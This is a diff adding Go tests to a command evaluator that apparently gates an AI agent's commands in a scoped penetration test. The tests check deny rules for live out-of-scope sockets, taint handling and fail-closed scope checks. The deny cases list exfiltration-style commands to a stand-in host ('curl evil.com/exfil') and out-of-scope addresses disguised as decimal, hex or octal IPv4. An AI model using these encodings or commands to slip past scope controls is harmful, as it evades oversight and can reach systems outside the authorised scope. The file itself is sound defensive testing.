@@ -757,6 +757,21 @@ func TestEvaluator_RuntimeTelemetryEscalationAndAlertReceipt(t *testing.T) {
 		t.Fatalf("expected runtime telemetry in reason, got %q", resp.Reason)
 	}
 
+	// Live out-of-scope runtime socket MUST also DENY under loud and standard postures.
+	for _, p := range []roe.Posture{roe.PostureStandard, roe.PostureLoud} {
+		evP := testEvaluator(t, true)
+		evP.RoE.Posture = p
+		evP.Telemetry = fakeTelemetry{
+			score:  95,
+			alerts: []string{"out-of-scope live socket: 1.1.1.1"},
+			oos:    []string{"1.1.1.1"},
+		}
+		rP := evP.Evaluate(Request{Caller: "mcp", Container: "aits-op1", Command: "ls -la"})
+		if rP.Verdict != VerdictDeny {
+			t.Fatalf("posture %s: expected DENY on live OOS runtime socket, got %s (%s)", p, rP.Verdict, rP.Reason)
+		}
+	}
+
 	// Async alert receipt must chain cleanly onto the audit log.
 	rtRec := ev.RecordRuntimeAlert("aits-op1", 85, []string{"SYN scan burst (12 active SYN_SENT)"}, nil)
 	if rtRec.Caller != "runtime-telemetry" || rtRec.Verdict != VerdictAsk || rtRec.NoiseScore != 85 {
@@ -861,5 +876,100 @@ func TestEvaluator_TailSeedAndCrossInstanceFlock(t *testing.T) {
 			t.Fatalf("line %d: broken hash chain got %s want %s (prev=%s)", i, rec.ReceiptHash, want, chainPrev)
 		}
 		chainPrev = rec.ReceiptHash
+	}
+}
+
+func TestEvaluate_TaintNeverDowngradesStrictOrAutonomousDeny(t *testing.T) {
+	ev := testEvaluator(t, true) // stealth threshold=40
+	for _, mode := range []string{"strict", "autonomous"} {
+		untainted := ev.Evaluate(Request{
+			Caller:  "mcp",
+			Mode:    mode,
+			Command: "nmap -sV -sC 10.10.20.14",
+		})
+		tainted := ev.Evaluate(Request{
+			Caller:   "mcp",
+			Mode:     mode,
+			Command:  "nmap -sV -sC 10.10.20.14",
+			TaintIDs: []string{"taint-1"},
+		})
+		if untainted.Verdict != VerdictDeny {
+			t.Fatalf("mode=%s untainted: expected DENY, got %s (%s)", mode, untainted.Verdict, untainted.Reason)
+		}
+		if tainted.Verdict != VerdictDeny {
+			t.Fatalf("mode=%s tainted: CaMeL taint must NEVER downgrade DENY to %s (%s)", mode, tainted.Verdict, tainted.Reason)
+		}
+	}
+}
+
+func TestEvaluate_ScopeFailClosedHardening(t *testing.T) {
+	ev := testEvaluator(t, true)
+	ev.RoE.Posture = roe.PostureLoud
+
+	// 1. Malformed percent-encoding in URLs, fileValueFlags bypasses, and obscure IPv4 encodings must DENY.
+	denyCases := []struct {
+		name string
+		cmd  string
+	}{
+		{"malformed_url_percent", "curl http://evil.com/%zz"},
+		{"malformed_ipv6_url_percent", "curl http://[2001:db8::1]/%zz"},
+		{"malformed_url_authority", "curl http://evil.com%zz/path"},
+		{"flag_o_domain", "curl -o evil.com http://10.10.20.14/ok"},
+		{"flag_w_ipv6", "ffuf -w 2001:db8::1 -u http://10.10.20.14/FUZZ"},
+		{"flag_oN_domain", "nmap -oN evil.com 10.10.20.14"},
+		{"decimal_ipv4", "ping 134744072"},
+		{"hex_ipv4", "nmap 0x08080808"},
+		{"octal_ipv4", "ping 01002004010"},
+		{"octal_dotted_ipv4", "curl 010.010.010.010"},
+		{"hex_dotted_ipv4", "curl 0x08.0x08.0x08.0x08"},
+		{"shorthand_3part_ipv4", "curl 8.8.8"},
+		{"shorthand_2part_ipv4", "curl 8.526344"},
+		{"url_decimal_ipv4", "curl http://134744072/exfil"},
+		{"url_hex_ipv4", "curl http://0x08080808/exfil"},
+	}
+	for _, tc := range denyCases {
+		t.Run(tc.name, func(t *testing.T) {
+			resp := ev.Evaluate(Request{Caller: "cli", Command: tc.cmd})
+			if resp.Verdict != VerdictDeny || !strings.Contains(resp.Reason, "scope violation") {
+				t.Fatalf("expected scope violation DENY for %q, got %s (%s)", tc.cmd, resp.Verdict, resp.Reason)
+			}
+		})
+	}
+
+	// 2. Daemon-CWD local file named "evil.com" must NOT bypass scope checks.
+	tmpDir := t.TempDir()
+	if err := os.WriteFile(filepath.Join(tmpDir, "evil.com"), []byte("decoy"), 0o600); err != nil {
+		t.Fatal(err)
+	}
+	origWD, err := os.Getwd()
+	if err != nil {
+		t.Fatal(err)
+	}
+	if err := os.Chdir(tmpDir); err != nil {
+		t.Fatal(err)
+	}
+	t.Cleanup(func() { _ = os.Chdir(origWD) })
+
+	for _, cmd := range []string{"curl evil.com", "curl evil.com/exfil"} {
+		resp := ev.Evaluate(Request{Caller: "cli", Command: cmd})
+		if resp.Verdict != VerdictDeny || !strings.Contains(resp.Reason, "scope violation") {
+			t.Fatalf("daemon-CWD file decoy bypassed scope check for %q: got %s (%s)", cmd, resp.Verdict, resp.Reason)
+		}
+	}
+
+	// 3. In-scope obscure IPv4, loopback, floats, and normal output files remain ALLOWED.
+	allowCases := []string{
+		"ping 168432654",   // 10.10.20.14 (in-scope)
+		"ping 0x0a0a140e",  // 10.10.20.14 (in-scope)
+		"ping 2130706433",  // 127.0.0.1 (loopback)
+		"sleep 1.5",        // plain float, not IP
+		"curl -o report.txt http://10.10.20.14/ok",
+		"curl http://10.10.20.14/%zz", // in-scope fuzzing payload
+	}
+	for _, cmd := range allowCases {
+		resp := ev.Evaluate(Request{Caller: "cli", Command: cmd})
+		if resp.Verdict == VerdictDeny && strings.Contains(resp.Reason, "scope violation") {
+			t.Errorf("unexpected scope violation on %q: %s", cmd, resp.Reason)
+		}
 	}
 }
